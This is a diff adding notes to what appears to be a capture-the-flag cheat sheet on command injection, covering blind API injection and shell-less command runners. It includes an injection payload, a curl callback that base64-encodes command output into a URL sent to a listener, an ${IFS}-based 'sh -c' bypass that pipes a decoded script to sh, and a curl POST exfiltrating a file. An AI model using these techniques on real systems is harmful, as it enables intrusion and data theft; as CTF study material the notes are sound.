@@ -210,6 +210,29 @@ curl -X POST http://target/ -d "ip=127.0.0.1%0acat%20flag.txt"
 When cat/head/less blocked: `sed -n p flag.txt`, `awk '{print}'`, `tac flag.txt`
 Common missed: `;` semicolons, backticks, `$()` substitution
 
+**Blind API variant — generated-file responses:** A command-injectable API may return a generated file rather than command stdout. An empty HTTP 200 is not evidence that execution failed. Confirm execution with a controlled callback and test metacharacters against the actual command context; guessed webroot marker paths may simply be inaccessible.
+
+To carry output in a callback URL path, base64-encode the entire command group in a subshell, disable line wrapping, and translate `+/` to `-_`:
+
+```sh
+# Target-side shell fragment; replace the listener and adapt the injection wrapper.
+curl "http://<LISTENER>/$( (id; pwd) | base64 -w0 | tr '+/' '-_')"
+```
+
+Decode the received path as URL-safe base64. Without the subshell, the pipeline may encode only the final command's output. This requires target-side command substitution, the relevant tools, and outbound HTTP; keep output small enough for URL limits.
+
+[Evidence](../training/lessons/ctf-web/lessons.md#ctf-web-2026-11-25-blind-api-command-injection-exfiltrated-through-base64-url-c---blind-api-command-injection-exfiltrated-through-base64-url-callbacks)
+
+**No-shell runner variant:** If substitutions remain literal and separators fail, distinguish argument execution from shell parsing. A runner using `shell=False` can still launch a shell explicitly if executable selection is unrestricted. In the observed whitespace-splitting runner, `sh -c id>/tmp/out` kept the script in one argument; a complex script used `sh -c echo${IFS}<B64>|base64${IFS}-d|sh` with no literal spaces inside that argument.
+
+Here `<B64>` is a placeholder for the encoded script, not literal shell input. `${IFS}` expands only after the launched shell parses the script; ordinary quote wrapping may not survive a naive whitespace splitter.
+
+When stdout is discarded, have the decoded script write a proof file and send it with `curl -X POST --data-binary @/tmp/out http://<LISTENER>/exfil`. An immediate HTTP response or ineffective timing probe can reflect queued execution, so use observed output/callbacks to verify the result.
+
+**Prerequisites:** Permission to select `sh`, a `-c` script preserved as one argument, and the required shell/tools/egress. `shell=False` itself is not a vulnerability when executable and arguments are properly constrained.
+
+[Evidence](../training/lessons/ctf-web/lessons.md#ctf-web-2026-12-01-no-shell-command-runner-still-yields-shell-via-sh-c---no-shell-command-runner-still-yields-shell-via-sh--c)
+
 ### Sendmail Parameter Injection via CGI (SECCON 2015)
 
 When CGI scripts pass user input to `sendmail` via `open()` pipe:
